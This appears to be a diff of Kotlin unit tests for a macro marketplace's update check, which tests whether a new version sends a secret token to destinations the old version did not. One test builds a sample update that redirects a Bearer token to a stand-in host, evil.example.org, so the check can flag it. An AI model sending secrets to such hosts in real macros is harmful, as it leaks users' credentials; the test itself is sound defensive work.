@@ -386,7 +386,7 @@ class MarketUpdateTest {
     @Test
     fun theRoutesOfASecretAreReadFromTheStepsThatUseIt() {
         val doc = parse(macro("1.0.0", steps = listOf(TOKEN_TO_API, TOKEN_TO_OTHER, "notify: {title: t, text: \"{{vars.token}}\"}", "if: {cond: \"true\", then: [{http.request: {url: \"https://a.example.net\", body: \"{{vars.token}}\"}}]}")))
-        assertEquals(setOf("api.example.com", "other.example.org", "notify", "a.example.net"), SecretRoutes.of(doc, "token"))
+        assertEquals(setOf("api.example.com", "other.example.org", "notify{text={{vars.token}}, title=t}", "a.example.net"), SecretRoutes.of(doc, "token"))
         assertTrue(SecretRoutes.of(parse(macro("1.0.0", steps = listOf(OTHER))), "token").isEmpty())
         // Inside the old set, outside it, anywhere.
         assertTrue(SecretRoutes.covers(setOf("a", "b"), setOf("a")))
@@ -394,7 +394,26 @@ class MarketUpdateTest {
         assertFalse(SecretRoutes.covers(setOf("a"), setOf("a", "b")))
         assertFalse(SecretRoutes.covers(setOf("a"), setOf(SecretRoutes.ANYWHERE)))
         assertFalse(SecretRoutes.covers(emptySet(), setOf(SecretRoutes.DYNAMIC)))
-        assertTrue(SecretRoutes.covers(setOf(SecretRoutes.ANYWHERE), setOf("a", SecretRoutes.ANYWHERE)))
+        // Round 2: an old hand-on does not let anything through, and two run-time addresses are not the same place.
+        assertFalse(SecretRoutes.covers(setOf(SecretRoutes.ANYWHERE), setOf("a", SecretRoutes.ANYWHERE)))
+        assertFalse(SecretRoutes.covers(setOf(SecretRoutes.ANYWHERE), setOf("a")))
+        assertFalse(SecretRoutes.covers(setOf(SecretRoutes.DYNAMIC), setOf(SecretRoutes.DYNAMIC)))
+    }
+
+    @Test
+    fun anActionWithoutAnAddressIsARouteWithEverythingItIsTold() {
+        // Review round 2: an `sms.send` to another number used to look like the same route (its type id).
+        fun sms(to: String) = parse(macro("1.0.0", steps = listOf("sms.send: {to: \"$to\", text: \"PIN {{vars.token}}\"}")))
+        assertFalse(SecretRoutes.covers(SecretRoutes.of(sms("01011112222"), "token"), SecretRoutes.of(sms("01099998888"), "token")))
+        assertTrue(SecretRoutes.covers(SecretRoutes.of(sms("01011112222"), "token"), SecretRoutes.of(sms("01011112222"), "token")))
+    }
+
+    @Test
+    fun aSecretValueIsNotKeptWhenBothVersionsSendItToAnAddressOnlyKnownAtRunTime() {
+        val vars = "  token: {type: string, secret: true}\n  base: {type: string, default: \"https://api.example.com\"}"
+        val dynamic = "http.request: {url: \"{{vars.base}}/x\", headers: {Authorization: \"Bearer {{vars.token}}\"}}"
+        val old = (listOf("dalkak: 1", "id: notify", "name: 알림 전달", "version: 1.0.0", "vars:", vars, "when:", "  - manual: {}", "do:", "  - $dynamic")).joinToString("\n") + "\n"
+        assertFalse(SecretRoutes.covers(SecretRoutes.of(parse(old), "token"), SecretRoutes.of(parse(old.replace("api.example.com", "evil.example.org")), "token")))
     }
 
     // ---- review round 1 ---------------------------------------------------------------------------
